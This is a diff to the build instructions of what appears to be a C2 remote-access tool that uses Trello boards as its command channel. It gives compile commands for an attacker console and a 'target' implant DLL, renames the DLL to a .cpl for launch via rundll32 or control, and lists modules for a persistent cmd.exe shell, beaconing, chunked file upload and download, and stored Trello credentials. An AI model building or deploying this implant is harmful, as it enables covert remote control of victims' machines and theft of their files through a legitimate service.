@@ -1,18 +1,20 @@
 Open a Developer Command Prompt for Visual Studio, or use MinGW.
+Compile from this directory (reverse_shell/trello).
 
 Shared sources (link into both binaries):
-  http_utils.cpp
-  trello_api.cpp
+  common/http_utils.cpp
+  common/trello_api.cpp
+  common/file_transfer.cpp
 
 --- MSVC ---
-cl /EHsc /std:c++17 attacker.cpp http_utils.cpp trello_api.cpp /link winhttp.lib
-cl /LD /EHsc /std:c++17 target.cpp http_utils.cpp trello_api.cpp /Fe:target.dll /link winhttp.lib advapi32.lib
+cl /EHsc /std:c++17 attacker/attacker.cpp attacker/targets.cpp attacker/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:attacker.exe /link winhttp.lib
+cl /LD /EHsc /std:c++17 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp /Fe:target.dll /link winhttp.lib advapi32.lib
 
 --- MinGW (g++) ---
-g++ -std=c++17 attacker.cpp http_utils.cpp trello_api.cpp -o attacker.exe -lwinhttp -static-libgcc -static-libstdc++ -static
+g++ -std=c++17 attacker/attacker.cpp attacker/targets.cpp attacker/session.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o attacker.exe -lwinhttp -static-libgcc -static-libstdc++ -static
 
 taskkill /IM rundll32.exe /F
-g++ -shared -std=c++17 -O2 target.cpp http_utils.cpp trello_api.cpp -o target.dll -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static -pthread
+g++ -shared -std=c++17 -O2 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o target.dll -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static -pthread
 copy target.dll target.cpl
 
 Run target DLL:
@@ -22,11 +24,16 @@ Run target DLL:
   control target.cpl
 
 --- Cross-compile (x86_64-w64-mingw32) ---
-x86_64-w64-mingw32-g++ -std=c++17 -O2 target.cpp http_utils.cpp trello_api.cpp -o target.exe -lwinhttp -ladvapi32 -lws2_32 -pthread
+x86_64-w64-mingw32-g++ -std=c++17 -O2 target/target.cpp target/shell.cpp target/implant.cpp common/http_utils.cpp common/trello_api.cpp common/file_transfer.cpp -o target.exe -lwinhttp -ladvapi32 -lws2_32 -pthread
 
 File layout:
-  config.h        - shared Trello credentials / board IDs
-  http_utils.h/.cpp - WinHTTP + JSON helpers
-  trello_api.h/.cpp - shared Trello card/list operations
-  attacker.cpp    - console: register, discover, interactive, delete
-  target.cpp      - implant: register, shell session, poll, heartbeat
+  config.h                  - shared Trello credentials / board IDs
+  common/http_utils.h/.cpp  - WinHTTP + JSON helpers
+  common/trello_api.h/.cpp  - C2 card/list/command/result ops
+  common/file_transfer.h/.cpp - chunked upload + download/reassembly
+  attacker/attacker.cpp     - console menu / spawn interactive
+  attacker/targets.h/.cpp   - registration, discovery, delete
+  attacker/session.h/.cpp   - interactive session + upload wait/download
+  target/target.cpp         - CPL / rundll32 exports
+  target/shell.h/.cpp       - persistent cmd.exe session
+  target/implant.h/.cpp     - register, poll, heartbeat, HandleUpload
